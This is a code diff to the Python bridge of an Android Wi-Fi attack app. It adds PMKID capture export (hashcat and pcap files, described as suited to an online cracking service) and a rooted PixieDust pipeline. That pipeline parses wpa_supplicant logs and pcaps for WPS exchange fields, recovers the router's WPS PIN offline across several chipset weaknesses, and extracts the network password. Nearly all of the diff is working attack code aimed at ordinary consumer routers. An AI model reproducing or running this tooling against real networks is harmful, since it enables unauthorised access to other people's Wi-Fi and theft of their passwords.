@@ -19,6 +19,23 @@ from typing import Any, Callable, Dict, List, Optional
 
 logger = logging.getLogger("PIXIE_SCAN")
 
+# This module only ever loads inside the Android app.  Tell the USB drivers to
+# pick their relaxed timing profile even if Chaquopy does not export the usual
+# ANDROID_* variables (some OEM builds scrub the environment).
+os.environ.setdefault("PIXIE_ANDROID", "1")
+
+# Keep the MT7601U bring-up visible in logcat: its stage messages are INFO, and
+# Python's last-resort handler only emits WARNING and above, which hid the
+# "Probing ASIC" / "Downloading firmware" progress during device testing.
+for _log_name in ("wifit3.chips.mt7601u", "PIXIE_SCAN"):
+    _log = logging.getLogger(_log_name)
+    if not any(isinstance(h, logging.StreamHandler) for h in _log.handlers):
+        _handler = logging.StreamHandler()
+        _handler.setFormatter(logging.Formatter("%(name)s: %(message)s"))
+        _log.addHandler(_handler)
+    _log.setLevel(logging.INFO)
+    _log.propagate = False
+
 
 class _PyLoopWorker:
     """Owns a single persistent background daemon thread running an asyncio loop."""
@@ -133,6 +150,10 @@ class _BridgeUI:
 
     def error(self, msg: str):
         self._record("ERROR", msg)
+
+    def bad(self, msg: str):
+        """CLI-compatible alias for :meth:`error`."""
+        self.error(msg)
 
     def param(self, msg: str):
         """A protocol value dumped verbatim (E-Nonce, PKR, E-Hash...)."""
@@ -273,7 +294,11 @@ def start(
                     os.environ["WIFIT3_FORCE_CHIP"] = forced_chipset.lower()
 
             ui = _BridgeUI()
-            session = _safe_run(live.open_session(ui=ui), timeout=20.0)
+            # mt7601u on Android may retry its first control/MCU transfers for a
+            # few seconds each while the host controller settles; the old 20 s cap
+            # cut that recovery short and surfaced as a timeout.
+            open_timeout = 60.0 if (auto_chipset or "").lower() == "mt7601u" else 20.0
+            session = _safe_run(live.open_session(ui=ui), timeout=open_timeout)
             _active_session = session
             channels = list(getattr(session.iface, "supported_channels", []) or [])
             chipset = getattr(session.iface, "chipset", None) or auto_chipset or "unknown"
@@ -710,6 +735,48 @@ def _write_pmkid_hc22000(folder: str, bssid: str, ssid: str,
     return str(path)
 
 
+def _write_pmkid_pcap(folder: str, hc_path: str, beacon: bytes,
+                      m1_frame: bytes, m1_ts: float = 0.0) -> str:
+    """Write the AP beacon and the raw M1 EAPOL frame that carried the PMKID
+    into a libpcap file next to the ``.hc22000``.
+
+    The public OnlineHashCrack endpoint only accepts capture files and extracts
+    PMKID/EAPOL material server-side, so the same harvest is offered both as a
+    hashcat file and as a capture. Returns ``""`` when there is not enough
+    material (no beacon or no M1 frame) or the writer failed.
+    """
+    if not folder or not hc_path or not beacon or not m1_frame:
+        return ""
+    from pathlib import Path
+
+    from wifit3.persist.pcap import write_pcap
+
+    try:
+        base = Path(folder)
+        base.mkdir(parents=True, exist_ok=True)
+        name = Path(hc_path).name
+        if name.endswith(".hc22000"):
+            name = name[:-len(".hc22000")] + ".pcap"
+        else:
+            name = f"PMKID_{int(time.time())}.pcap"
+        path = base / name
+        ts = float(m1_ts or 0.0) or time.time()
+        records = [
+            (bytes(beacon), max(0.0, ts - 0.05)),
+            (bytes(m1_frame), ts),
+        ]
+        written = write_pcap(path, records)
+        if not path.is_file() or path.stat().st_size <= 24 or written <= 0:
+            try:
+                path.unlink()
+            except OSError:
+                pass
+            return ""
+        return str(path)
+    except Exception:
+        return ""
+
+
 def pmkid_attack(
     bssid: str,
     ssid: str,
@@ -732,6 +799,7 @@ def pmkid_attack(
         "pmkid": "",
         "client_mac": "",
         "path": "",
+        "pcap_path": "",
         "elapsed_s": 0.0,
         "attempts": 0,
         "notes": [],
@@ -766,16 +834,22 @@ def pmkid_attack(
                 timeout=max(30.0, float(timeout) + 45.0),
             )
             result = dict(result or {})
+            raw_frame = result.pop("pmkid_raw", b"") or b""
+            raw_ts = float(result.pop("pmkid_ts", 0.0) or 0.0)
+            beacon = result.pop("beacon_frame", b"") or b""
             for key, value in empty.items():
                 result.setdefault(key, value)
             if result.get("harvested") and result.get("pmkid"):
-                result["path"] = _write_pmkid_hc22000(
+                hc_path = _write_pmkid_hc22000(
                     folder,
                     bssid,
                     ssid,
                     result["pmkid"],
                     result.get("client_mac", ""),
                 )
+                result["path"] = hc_path
+                result["pcap_path"] = _write_pmkid_pcap(
+                    folder, hc_path, beacon, raw_frame, raw_ts)
             result["logs"] = ui.logs
             return result
         except BaseException as exc:
@@ -1458,3 +1532,412 @@ def test_driver(
                 libusb_fd.close_fd()
             except Exception:
                 pass
+
+
+# ---------------------------------------------------------------- root PixieDust
+#
+# The phone's own radio cannot enter monitor mode, but it CAN act as the WPS
+# registrar through Android's ``wpa_supplicant``.  With ``wps_reg <bssid> <pin>``
+# the AP (the enrollee) sends M1 and M3; a private ``wpa_supplicant`` started
+# with ``-ddd -K`` logs the AuthKey and a concurrent ``tcpdump`` keeps the full
+# 192-byte DH public keys (logcat truncates hexdumps longer than 32 bytes).
+# ``recover_pin`` then solves the PIN offline, exactly like an adapter capture.
+
+_ROOT_WSC_MESSAGES = {0x04: "M1", 0x05: "M2", 0x07: "M3"}
+_ROOT_SNAP_EAPOL = b"\xaa\xaa\x03\x00\x00\x00\x88\x8e"
+
+
+def _root_iter_pcap(data: bytes):
+    import struct as _struct
+
+    if len(data) < 24:
+        return
+    magic = data[:4]
+    if magic in (b"\xd4\xc3\xb2\xa1", b"\x4d\x3c\xb2\xa1"):
+        endian = "<"
+    elif magic in (b"\xa1\xb2\xc3\xd4", b"\xa1\xb2\x3c\x4d"):
+        endian = ">"
+    else:
+        return
+    linktype = _struct.unpack(endian + "I", data[20:24])[0] & 0x0FFFFFFF
+    off = 24
+    while off + 16 <= len(data):
+        incl = _struct.unpack(endian + "I", data[off + 8:off + 12])[0]
+        off += 16
+        chunk = data[off:off + incl]
+        off += incl
+        if not chunk:
+            return
+        yield linktype, chunk
+
+
+def _root_tlvs(blob: bytes) -> Dict[int, bytes]:
+    import struct as _struct
+
+    attrs: Dict[int, bytes] = {}
+    off = 0
+    while off + 4 <= len(blob):
+        aid, alen = _struct.unpack(">HH", blob[off:off + 4])
+        off += 4
+        value = blob[off:off + alen]
+        off += alen
+        if aid not in attrs:
+            attrs[aid] = value
+    return attrs
+
+
+def _root_eap_wsc(eapol: bytes):
+    """EAPOL -> EAP -> WFA expanded -> WSC TLVs."""
+    import struct as _struct
+
+    if len(eapol) < 5 or eapol[1] != 0:
+        return None
+    eapol_len = _struct.unpack(">H", eapol[2:4])[0]
+    eap = eapol[4:4 + eapol_len]
+    if len(eap) < 9 or eap[4] != 254:
+        return None
+    eap_len = _struct.unpack(">H", eap[2:4])[0]
+    end = eap_len if 5 <= eap_len <= len(eap) else len(eap)
+    body = eap[5:end]
+    if len(body) < 9:
+        return None
+    if body[0:3] != b"\x00\x37\x2a" or body[3:7] != b"\x00\x00\x00\x01":
+        return None
+    return _root_tlvs(body[9:])
+
+
+def _root_80211_eapol(frame: bytes):
+    if len(frame) < 24:
+        return None
+    fc0, fc1 = frame[0], frame[1]
+    subtype = (fc0 >> 4) & 0x0F
+    header = 30 if (fc1 & 0x03) == 0x03 else 24
+    if subtype & 0x08:  # QoS data
+        header += 2
+    idx = frame.find(_ROOT_SNAP_EAPOL, header, min(len(frame), header + 64))
+    if idx < 0:
+        return None
+    return frame[idx + len(_ROOT_SNAP_EAPOL):]
+
+
+# OneShot parity: the debug log of ``wpa_supplicant -dd -K`` carries every WSC
+# field as a hexdump.  On Android that log is logcat, which clips long lines, so
+# a field is accepted only when the bytes that survived match the declared
+# length; the pcap is still the authority for the 192-byte DH keys.
+_OS_FIELD_KEYS = {
+    "Enrollee Nonce": "e_nonce",
+    "DH peer Public Key": "pke",
+    "DH own Public Key": "pkr",
+    "AuthKey": "authkey",
+    "E-Hash1": "e_hash1",
+    "E-Hash2": "e_hash2",
+    "Network Key": "netkey",
+}
+_OS_FIELD_BYTES = {
+    "e_nonce": 16, "pke": 192, "pkr": 192,
+    "authkey": 32, "e_hash1": 32, "e_hash2": 32,
+}
+_OS_FIELD_RX = None
+
+
+def _root_log_fields(log_text: str) -> Dict[str, bytes]:
+    """WPS fields from a ``wpa_supplicant`` debug log (OneShot's parser)."""
+    import re as _re
+
+    global _OS_FIELD_RX
+    if _OS_FIELD_RX is None:
+        _OS_FIELD_RX = _re.compile(
+            r"(Enrollee Nonce|DH peer Public Key|DH own Public Key|AuthKey"
+            r"|E-Hash1|E-Hash2|Network Key) - hexdump\(len=(\d+)\):"
+            r"((?:[ \t]*[0-9A-Fa-f]{2})+)"
+        )
+    fields: Dict[str, bytes] = {}
+    for match in _OS_FIELD_RX.finditer(log_text or ""):
+        title, declared, chunk = match.group(1), int(match.group(2)), match.group(3)
+        key = _OS_FIELD_KEYS[title]
+        if key in fields:
+            continue
+        raw = bytes.fromhex(_re.sub(r"[ \t]+", "", chunk))
+        if key == "netkey":
+            # Any length is fine, but a clipped line is not a network key.
+            if raw and len(raw) == declared:
+                fields[key] = raw
+            continue
+        if len(raw) != declared or declared != _OS_FIELD_BYTES[key]:
+            continue
+        fields[key] = raw
+    return fields
+
+
+def _root_pcap_messages(path: str, bssid: str = "") -> Dict[str, Dict[int, bytes]]:
+    import struct as _struct
+
+    if not path or not os.path.exists(path) or os.path.getsize(path) <= 24:
+        return {}
+    with open(path, "rb") as handle:
+        data = handle.read()
+    found: Dict[str, Dict[int, bytes]] = {}
+    want = (bssid or "").replace("-", ":").lower()
+    for linktype, packet in _root_iter_pcap(data):
+        src = dst = b""
+        eapol = None
+        if linktype == 1:  # Ethernet (tcpdump on wlan0 in managed mode)
+            if len(packet) < 14 or _struct.unpack(">H", packet[12:14])[0] != 0x888E:
+                continue
+            dst, src = packet[0:6], packet[6:12]
+            eapol = packet[14:]
+        elif linktype == 127:  # radiotap
+            if len(packet) < 4:
+                continue
+            radiotap_len = _struct.unpack("<H", packet[2:4])[0]
+            frame = packet[radiotap_len:] if 4 <= radiotap_len <= len(packet) else packet
+            if len(frame) >= 22:
+                dst, src = frame[4:10], frame[10:16]
+            eapol = _root_80211_eapol(frame)
+        elif linktype in (105, 0):  # raw 802.11
+            if len(packet) >= 22:
+                dst, src = packet[4:10], packet[10:16]
+            eapol = _root_80211_eapol(packet)
+        if eapol is None:
+            continue
+        attrs = _root_eap_wsc(eapol)
+        if not attrs:
+            continue
+        raw_type = attrs.get(0x1022)
+        if not raw_type:
+            continue
+        name = _ROOT_WSC_MESSAGES.get(raw_type[0])
+        if not name or name in found:
+            continue
+        if want:
+            src_s = ":".join(f"{b:02x}" for b in src)
+            dst_s = ":".join(f"{b:02x}" for b in dst)
+            if name in ("M1", "M3") and src_s != want:
+                continue
+            if name == "M2" and dst_s != want:
+                continue
+        found[name] = attrs
+    return found
+
+
+def _root_authkey(log_text: str) -> bytes:
+    return _root_log_fields(log_text).get("authkey", b"")
+
+
+_ROOT_CACHE: Dict[tuple, tuple] = {}
+
+
+def _root_stamp(path: str):
+    """(size, mtime) so a cached parse is reused only while the file is unchanged."""
+    try:
+        st = os.stat(path)
+        return (st.st_size, st.st_mtime_ns)
+    except OSError:
+        return (0, 0)
+
+
+def _root_sources(pcap_path: str, log_path: str = "", bssid: str = ""):
+    """Merge the pcap and the supplicant log into one set of WSC fields.
+
+    The transcript reads the same two files twice (``root_fields`` for the
+    ``[P]`` lines, then ``root_recover`` for the PIN), so the parse is memoised
+    per unchanged file pair: on the phone the second pass cost a visible pause.
+    """
+    key = (pcap_path, log_path, bssid, _root_stamp(pcap_path),
+           _root_stamp(log_path) if log_path else (0, 0))
+    cached = _ROOT_CACHE.get(key)
+    if cached is not None:
+        return cached
+    log_text = ""
+    if log_path and os.path.exists(log_path):
+        with open(log_path, "r", encoding="utf-8", errors="replace") as handle:
+            log_text = handle.read()
+    from_log = _root_log_fields(log_text)
+
+    messages = _root_pcap_messages(pcap_path, bssid)
+    m1 = messages.get("M1", {})
+    m2 = messages.get("M2", {})
+    m3 = messages.get("M3", {})
+    fields = {
+        "pke": m1.get(0x1032, b"") or from_log.get("pke", b""),
+        "e_nonce": m1.get(0x101A, b"") or from_log.get("e_nonce", b""),
+        "enrollee_mac": m1.get(0x1020, b""),
+        "pkr": m2.get(0x1032, b"") or from_log.get("pkr", b""),
+        "e_hash1": m3.get(0x1014, b"") or from_log.get("e_hash1", b""),
+        "e_hash2": m3.get(0x1015, b"") or from_log.get("e_hash2", b""),
+        "authkey": from_log.get("authkey", b""),
+        "netkey": from_log.get("netkey", b""),
+    }
+    sizes = [
+        ("M1 DH key", "pke", 192),
+        ("M1 nonce", "e_nonce", 16),
+        ("M2 DH key", "pkr", 192),
+        ("M3 E-Hash1", "e_hash1", 32),
+        ("M3 E-Hash2", "e_hash2", 32),
+        ("AuthKey", "authkey", 32),
+    ]
+    missing = [name for name, key, size in sizes if len(fields[key]) != size]
+    if len(_ROOT_CACHE) > 4:
+        _ROOT_CACHE.clear()
+    _ROOT_CACHE[key] = (fields, missing, sorted(messages))
+    return fields, missing, sorted(messages)
+
+
+def _rtl_nonce_candidate(nonce: bytes) -> bool:
+    """Whether a nonce has the shape glibc's 31-bit ``random()`` produces.
+
+    Pixiewps uses the same test before spending time on the RTL819x timestamp
+    sweep.  A random 16-byte nonce passes only one time in sixteen, so the
+    automatic search costs little on APs that cannot be RTL819x.
+    """
+    return len(nonce) == 16 and not any(nonce[i] & 0x80 for i in (0, 4, 8, 12))
+
+
+def root_prepare() -> bool:
+    """Warm the offline-recovery import while the shell exchange is still running.
+
+    The first ``root_recover`` used to pay the import of the whole recovery
+    stack; started up front, that work overlaps the capture and the terminal
+    does not stall between the capture and the PIN search.
+    """
+    try:
+        _root_log_fields("")  # compiles the field regex once
+        from wifit3.campaigns.wps import pixie_native
+        from wifit3.campaigns.wps.pixie import PixieBundle, PixieMode, recover_pin  # noqa: F401
+        pixie_native.available()  # dlopen the bundled pixiewps before it is needed
+        return True
+    except BaseException as exc:
+        logger.error("PIXIE_SCAN: root_prepare() failed: %s", exc)
+        return False
+
+
+def root_fields(pcap_path: str, log_path: str = "", bssid: str = "") -> Dict[str, Any]:
+    """The six WSC values, for the OneShot-style ``[P]`` transcript lines."""
+    empty = {"ok": False, "error": "", "pke": "", "pkr": "", "e_nonce": "",
+             "e_hash1": "", "e_hash2": "", "authkey": ""}
+    try:
+        fields, missing, _seen = _root_sources(pcap_path, log_path, bssid)
+        out = {key: fields[key].hex() for key in
+               ("pke", "pkr", "e_nonce", "e_hash1", "e_hash2", "authkey")}
+        if missing:
+            return {**empty, **out, "error": "capture incomplete: missing " + ", ".join(missing)}
+        return {**empty, **out, "ok": True}
+    except BaseException as exc:
+        logger.error("PIXIE_SCAN: root_fields() failed: %s", exc)
+        return {**empty, "error": str(exc)}
+
+
+def root_recover(pcap_path: str, log_path: str = "", bssid: str = "",
+                 deep: bool = False) -> Dict[str, Any]:
+    """Offline PixieDust recovery from a rooted ``wpa_supplicant`` exchange.
+
+    Mirrors kimocoder's OneShot: the WSC fields are read from the supplicant's
+    ``-dd -K`` debug log when a field is complete, and from the pcap otherwise
+    (the pcap is authoritative for the 192-byte DH keys on Android, where the
+    log is logcat and clips long hexdumps).  A ``Network Key`` seen in the log
+    is returned as ``psk`` so a successful exchange never needs a second one.
+    """
+    started = time.time()
+    empty: Dict[str, Any] = {
+        "ok": False, "error": "", "pin": "", "mode": "", "seconds": 0.0,
+        "notes": [], "pke": "", "pkr": "", "e_nonce": "", "e_hash1": "",
+        "e_hash2": "", "authkey": "", "enrollee_mac": bssid or "", "psk": "",
+    }
+    try:
+        fields, missing, seen = _root_sources(pcap_path, log_path, bssid)
+        pke = fields["pke"]
+        pkr = fields["pkr"]
+        e_nonce = fields["e_nonce"]
+        mac_e = fields["enrollee_mac"]
+        e_hash1 = fields["e_hash1"]
+        e_hash2 = fields["e_hash2"]
+        authkey = fields["authkey"]
+        if missing:
+            return {
+                **empty,
+                "error": "capture incomplete: missing " + ", ".join(missing)
+                         + " (pcap held " + (", ".join(seen) or "nothing") + ")",
+            }
+
+        from wifit3.campaigns.wps import pixie_native
+        from wifit3.campaigns.wps.pixie import PixieBundle, PixieMode, recover_pin
+
+        bundle = PixieBundle(
+            pke=pke,
+            pkr=pkr,
+            e_hash1=e_hash1,
+            e_hash2=e_hash2,
+            e_nonce=e_nonce,
+            authkey=authkey,
+            enrollee_mac=mac_e if len(mac_e) == 6 else None,
+        )
+        labels = {
+            PixieMode.NULL_SECRET: "null",
+            PixieMode.STATIC_SECRET: "static",
+            PixieMode.RALINK: "ralink",
+            PixieMode.RTL819X: "rtl819x",
+            PixieMode.ECOS_SIMPLE: "ecos",
+        }
+        # Ralink/MediaTek is by far the common case for the rooted supplicant
+        # captures this app makes, and it fails in microseconds on other chips;
+        # trying it first skips the two full 10,000-value sweeps (~4 s here).
+        modes = [PixieMode.RALINK, PixieMode.NULL_SECRET, PixieMode.STATIC_SECRET]
+        # OneShot's pixiewps runs the RTL819x timestamp search automatically.
+        # Doing the same here is what turns "PIN not found" into a hit on
+        # Realtek-based APs.  The bundled C library makes that search cost the
+        # same few seconds as OneShot, so it is always worth trying when the
+        # native library is present; the pure-Python sweep still needs the
+        # glibc nonce shape (or the deep setting) to avoid a minute of work.
+        native = pixie_native.available()
+        if native or deep or _rtl_nonce_candidate(e_nonce):
+            modes.append(PixieMode.RTL819X)
+        if native:
+            # pixiewps' auto sequence ends with the eCos seed sweep.  It is
+            # only cheap in C (~0.2 s), so keep the Python path as it was.
+            modes.append(PixieMode.ECOS_SIMPLE)
+        notes: List[str] = []
+        pin = ""
+        mode = ""
+        # One call with every mode reuses the same 10,000-entry PSK cache.
+        outcome = recover_pin(bundle, modes=modes, deep=deep)
+        if outcome.pin is not None:
+            pin = str(outcome.pin)
+            mode = labels[outcome.mode]
+        elif outcome.first_half is not None:
+            notes.append(
+                f"first half {outcome.first_half} proven by {labels[outcome.mode]}"
+            )
+
+        capture = {
+            "pke": pke.hex(),
+            "pkr": pkr.hex(),
+            "e_nonce": e_nonce.hex(),
+            "e_hash1": e_hash1.hex(),
+            "e_hash2": e_hash2.hex(),
+            "authkey": authkey.hex(),
+            "enrollee_mac": ":".join(f"{b:02x}" for b in mac_e) if len(mac_e) == 6 else "",
+        }
+
+        psk = ""
+        netkey = fields["netkey"]
+        if netkey:
+            try:
+                candidate = netkey.decode("utf-8")
+                if candidate.isprintable() and "\x00" not in candidate:
+                    psk = candidate
+            except UnicodeDecodeError:
+                psk = ""
+
+        if not pin:
+            return {
+                **empty, **capture, "notes": notes, "psk": psk,
+                "seconds": round(time.time() - started, 3),
+                "error": "PIN not found in this exchange",
+            }
+        return {
+            **empty, **capture, "ok": True, "pin": pin, "mode": mode,
+            "notes": notes, "psk": psk, "seconds": round(time.time() - started, 3),
+        }
+    except BaseException as exc:
+        logger.error("PIXIE_SCAN: root_recover() failed: %s\n%s", exc, traceback.format_exc())
+        return {**empty, "error": str(exc), "traceback": traceback.format_exc()}
